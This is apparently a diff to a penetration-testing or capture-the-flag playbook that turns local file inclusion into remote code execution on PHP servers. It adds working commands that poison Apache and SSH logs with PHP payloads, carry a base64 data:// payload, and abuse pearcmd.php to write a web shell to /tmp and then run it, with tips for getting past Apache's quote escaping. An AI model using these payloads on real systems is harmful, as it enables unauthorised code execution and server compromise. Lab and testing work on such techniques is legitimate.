@@ -184,9 +184,15 @@ Every vector below is proven with `RS7F3Q` echoed or a single OOB ping to `TOKEN
 real shell. Clean up any planted line/file afterward.
 ```
 # 1. WEB-LOG POISONING  (write marker into a log, then LFI the log)
-curl -s HOST -A '<?php echo "RS7F3Q"; ?>'                    # User-Agent lands in access.log
+#   CRITICAL: use BACKTICK or SINGLE-QUOTE syntax inside the injected PHP — Apache escapes
+#   double-quotes in the User-Agent field as \", which breaks PHP parsing when the log is
+#   included. Backticks bypass this entirely and avoid shell quoting traps.
+curl -s HOST -A '<?php echo `id`; ?>'                         # backtick: safe in Apache logs
+curl -s HOST -A "<?php echo 'RS7F3Q'; ?>"                     # single-quote PHP string: also safe
 #   then include: /var/log/apache2/access.log  (or nginx/access.log, IIS W3SVC log)
 curl -s "HOST/<?php echo 'RS7F3Q';?>"                        # path lands in error.log on 400/404
+#   RCE-gated flag read (flag is inside <?php ?> tags — including it executes, suppressing output):
+curl -s HOST -A '<?php echo `cat /FLAG.php`; ?>'              # backtick runs cat, echoes raw PHP source
 
 # 2. SSH / AUTH.LOG POISONING
 ssh '<?php echo "RS7F3Q"; ?>'@HOST                           # failed-login username -> /var/log/auth.log
@@ -212,6 +218,12 @@ curl -s HOST -A '<?php echo "RS7F3Q"; ?>'                    # then include /pro
 
 # 9. data:// , php://input , expect://   (when allow_url_include=On / expect loaded)
 data://text/plain;base64,PD9waHAgZWNobyAnUlM3RjNRJzsgPz4=   # base64 of <?php echo 'RS7F3Q'; ?>
+
+# 10. PEARCMD.PHP HIJACK  (no allow_url_include needed; works with prefix-forced sinks)
+#   If /usr/local/lib/php/pearcmd.php exists (Debian/Ubuntu PHP packages), include it with
+#   query-string arguments to write an arbitrary PHP file, then include that file:
+curl -s "HOST/vuln.php?id=../../../../usr/local/lib/php/pearcmd.php&+-c+/tmp/rs.php+-d+man_dir=<?=system('id')?>+-s+"
+curl -s "HOST/vuln.php?id=../../../../tmp/rs.php"             # execute the written payload
 ```
 
 ---
